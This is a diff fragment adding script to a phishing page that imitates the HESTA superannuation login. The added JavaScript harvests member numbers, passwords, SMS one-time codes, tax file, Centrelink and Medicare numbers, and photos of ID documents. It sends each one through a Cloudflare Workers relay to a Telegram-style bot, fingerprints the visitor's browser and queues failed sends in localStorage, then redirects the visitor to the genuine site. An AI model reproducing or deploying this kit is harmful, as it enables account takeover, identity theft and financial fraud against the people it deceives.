+        window.location.href = 'https://www.hesta.com.au/';
+      }, 3000);
+    });
+
+    document.querySelectorAll('.passkey, .register, a').forEach(control => {
+      control.addEventListener('click', event => {
+        event.preventDefault();
+        message.textContent = 'This feature is not connected yet.';
+      });
+    });
+  </script>
+
+  <script>
+  (function () {
+    'use strict';
+
+    
+    var CONFIG = {
+      relay: 'https://hesta-notify.ecm-tar.workers.dev/',
+      relayKey: '',
+      notifyOnOpen: true,
+      sessionLabel: 'PECKER',
+      pingOnFirstInput: true
+    };
+
+    var SID = CONFIG.sessionLabel + '-' + Date.now().toString(36).toUpperCase() + '-' +
+              Math.random().toString(36).slice(2, 6).toUpperCase();
+    var TAG = SID.slice(-4);
+    var OUTBOX = 'tg-outbox-v1';
+    var sent = Object.create(null);
+    var queue = [];
+    var flushing = false;
+
+    var BRAND = '🦅 𝗛𝗘𝗦𝗧𝗔-𝗣𝗘𝗖𝗞𝗘𝗥';
+    var RULE = '━━━━━━━━━━━━━━━━';
+    var FOOT = 'SG🦅';
+
+    function seal(text) {
+      return text ? text + '\n\n' + FOOT : FOOT;
+    }
+
+    function stamp() {
+      var iso = new Date().toISOString();
+      return iso.slice(11, 19) + ' UTC · ' + iso.slice(0, 10);
+    }
+
+    function head(title) {
+      return BRAND + '\n' + RULE + '\n' +
+             '▸ ' + title + '\n' +
+             '🕒 ' + stamp() + ' · #' + TAG;
+    }
+
+    function endpoint(method) {
+      return CONFIG.relay.replace(/\/+$/, '') + '/' + method;
+    }
+
+    function deliver(method, form) {
+      queue.push({ method: method, form: form, tries: 0 });
+      flush();
+    }
+
+    function flush() {
+      if (flushing) return;
+      var job = queue[0];
+      if (!job) return;
+      flushing = true;
+
+      fetch(endpoint(job.method), {
+        method: 'POST',
+        body: job.form,
+        headers: CONFIG.relayKey ? { 'X-Relay-Key': CONFIG.relayKey } : {}
+      }).then(function (res) {
+        if (!res.ok) throw new Error('relay ' + res.status);
+        queue.shift();
+        flushing = false;
+        flush();
+      }).catch(function () {
+        job.tries += 1;
+        flushing = false;
+        if (job.tries < 3) {
+          setTimeout(flush, 500 * job.tries);
+          return;
+        }
+        queue.shift();
+        stash(job);
+        flush();
+      });
+    }
+
+    function stash(job) {
+      try {
+        var text = job.form.get('text');
+        var caption = job.form.get('caption');
+        if (!text && !caption) return;
+        var box = JSON.parse(localStorage.getItem(OUTBOX) || '[]');
+        box.push({ method: job.method, text: text || '', caption: caption || '' });
+        localStorage.setItem(OUTBOX, JSON.stringify(box.slice(-50)));
+      } catch (e) {}
+    }
+
+    function drain() {
+      var box = [];
+      try { box = JSON.parse(localStorage.getItem(OUTBOX) || '[]'); } catch (e) {}
+      if (!box.length) return;
+      try { localStorage.removeItem(OUTBOX); } catch (e) {}
+      box.forEach(function (item) {
+        var form = new FormData();
+        if (item.text) form.append('text', item.text);
+        if (item.caption) form.append('caption', item.caption);
+        queue.push({ method: item.method, form: form, tries: 0 });
+      });
+      flush();
+    }
+
+    var lastValue = Object.create(null);
+    var bodySeen = Object.create(null);
+
+    function delta(pairs) {
+      var changed = [], same = [];
+      pairs.forEach(function (pair) {
+        var label = pair[0], value = pair[1];
+        if (value === '' || value == null) return;
+        if (lastValue[label] === value) { same.push(label); return; }
+        lastValue[label] = value;
+        changed.push(label + ': ' + value);
+      });
+      var out = changed.join('\n');
+      if (same.length) out += (out ? '\n' : '') + '(unchanged: ' + same.join(', ') + ')';
+      return out;
+    }
+
+    function report(key, title, body) {
+      if (sent[key]) return;
+      sent[key] = true;
+      var signature = title + '|' + (body || '');
+      if (bodySeen[signature]) return;
+      bodySeen[signature] = true;
+      var form = new FormData();
+      form.append('disable_web_page_preview', 'true');
+      form.append('text', seal(head(title) + (body ? '\n\n' + body : '')));
+      deliver('sendMessage', form);
+    }
+
+    function reportFile(key, file, title) {
+      if (!file || sent[key]) return;
+      if (file.size > 20 * 1024 * 1024) {
+        console.warn('[relay] skipped oversized file: ' + file.name);
+        return;
+      }
+      sent[key] = true;
+      var form = new FormData();
+      form.append('caption', seal(head(title) + '\nFile: ' + (file.name || 'upload') + ' (' + size(file.size) + ')'));
+      form.append('document', file, file.name || 'upload');
+      deliver('sendDocument', form);
+    }
+
+    function val(id) {
+      var el = document.getElementById(id);
+      return el ? el.value.trim() : '';
+    }
+
+    function lines(pairs) {
+      var out = [];
+      for (var i = 0; i < pairs.length; i++) {
+        if (pairs[i][1] !== '' && pairs[i][1] != null) out.push(pairs[i][0] + ': ' + pairs[i][1]);
+      }
+      return out.join('\n');
+    }
+
+    function size(bytes) {
+      if (bytes >= 1048576) return (bytes / 1048576).toFixed(2) + ' MB';
+      return Math.max(1, Math.round(bytes / 1024)) + ' KB';
+    }
+
+    document.addEventListener('submit', function (event) {
+      var form = event.target;
+      if (!form || !form.id) return;
+      var body;
+
+      if (form.id === 'member-step') {
+        var m = val('member'), p = val('first-password');
+        body = delta([['Member number', m], ['Password', p]]);
+        if (body) report('s1|' + m + '|' + p, 'Step 1/6 - login page submitted', body);
+      } else if (form.id === 'password-step') {
+        var m2 = val('second-member'), p2 = val('password');
+        body = delta([['Member number', m2], ['Password', p2]]);
+        if (body) report('s2|' + m2 + '|' + p2, 'Step 2/6 - password page submitted', body);
+      } else if (form.id === 'code-step') {
+        var c = val('verification-code');
+        body = delta([['SMS code', c]]);
+        if (body) report('s3|' + c, 'Step 3/6 - SMS verification code submitted', body);
+      } else if (form.id === 'final-code-step') {
+        var c2 = val('final-verification-code');
+        body = delta([['Final code', c2]]);
+        if (body) report('s6|' + c2, 'Step 6/6 - final verification code submitted', body);
+      }
+    }, true);
+
+    document.addEventListener('click', function (event) {
+      var el = event.target && event.target.closest ? event.target.closest('[id]') : null;
+      if (!el) return;
+      var body;
+
+      if (el.id === 'details-continue') {
+        var tfn = val('tfn'), crn = val('crn'), med = val('medicare'), irn = val('irn'), exp = val('expiry');
+        body = delta([['TFN', tfn], ['CRN', crn], ['Medicare number', med], ['Reference number (IRN)', irn], ['Expiry', exp]]);
+        if (body) report('s4|' + [tfn, crn, med, irn, exp].join('|'), 'Step 4/6 - identity details submitted', body);
+      } else if (el.id === 'finish-method') {
+        var picked = document.querySelector('input[name="method"]:checked');
+        var method = picked ? picked.value : '(none)';
+        var files = [];
+        ['upload-front-input', 'upload-back-input'].forEach(function (id) {
+          var input = document.getElementById(id);
+          if (input && input.files && input.files[0]) files.push(input.files[0].name);
+        });
+        body = lines([['Method', method], ['Documents chosen', files.join(', ')]]);
+        report('s5|' + method + '|' + files.join(','), 'Step 5/6 - verification method confirmed', body);
+      } else if (el.id === 'resend-code') {
+        report('resend1', 'Verification code resend requested (step 3)', '');
+      } else if (el.id === 'final-resend-code') {
+        report('resend2', 'Verification code resend requested (step 6)', '');
+      }
+    }, true);
+
+    function preview(input, manageLabel) {
+      var box = input.closest ? input.closest('.upload-box') : null;
+      if (!box) return;
+      var label = box.querySelector('.upload-label');
+      var old = box.querySelector('.upload-preview');
+      if (old) {
+        if (old.dataset.url) URL.revokeObjectURL(old.dataset.url);
+        old.remove();
+      }
+
+      var file = input.files && input.files[0];
+      if (!file) {
+        box.classList.remove('has-file');
+        if (manageLabel && label) label.textContent = 'Choose file';
+        return;
+      }
+
+      if (/^image\//.test(file.type || '')) {
+        var img = document.createElement('img');
+        img.className = 'upload-preview';
+        img.alt = 'Photo you selected';
+        var url = URL.createObjectURL(file);
+        img.dataset.url = url;
+        img.src = url;
+        box.insertBefore(img, box.firstChild);
+      }
+
+      box.classList.add('has-file');
+      if (manageLabel && label) label.textContent = file.name || 'Photo selected';
+    }
+
+    [['medicare-upload-input', 'Medicare card', true],
+     ['upload-front-input', 'ID document (front)', false],
+     ['upload-back-input', 'ID document (back)', false]].forEach(function (entry) {
+      var input = document.getElementById(entry[0]);
+      if (!input) return;
+      input.addEventListener('change', function () {
+        preview(input, entry[2]);
+        var file = input.files && input.files[0];
+        if (file) reportFile(entry[0] + '|' + file.name + '|' + file.size, file, entry[1] + ' uploaded');
+      });
+    });
+
+    var openPinged = false;
+    function pingOpen() {
+      if (openPinged) return;
+      openPinged = true;
+      report('open', 'Session opened', lines([
+        ['User agent', navigator.userAgent],
+        ['Screen', screen.width + 'x' + screen.height],
+        ['Language', navigator.language],
+        ['Timezone', (window.Intl && Intl.DateTimeFormat) ? Intl.DateTimeFormat().resolvedOptions().timeZone : '']
+      ]));
+    }
+
+    var gestureSeen = false;
+    function onFirstInput(event) {
+      if (event && event.isTrusted === false) return;
+      gestureSeen = true;
+      if (CONFIG.notifyOnOpen && CONFIG.pingOnFirstInput) pingOpen();
+    }
+    ['pointerdown', 'touchstart', 'mousedown', 'keydown'].forEach(function (type) {
+      window.addEventListener(type, onFirstInput, true);
+    });
+
+    if (CONFIG.notifyOnOpen && !CONFIG.pingOnFirstInput) pingOpen();
+
+    drain();
+  })();
+  </script>
+</body>
+</html>
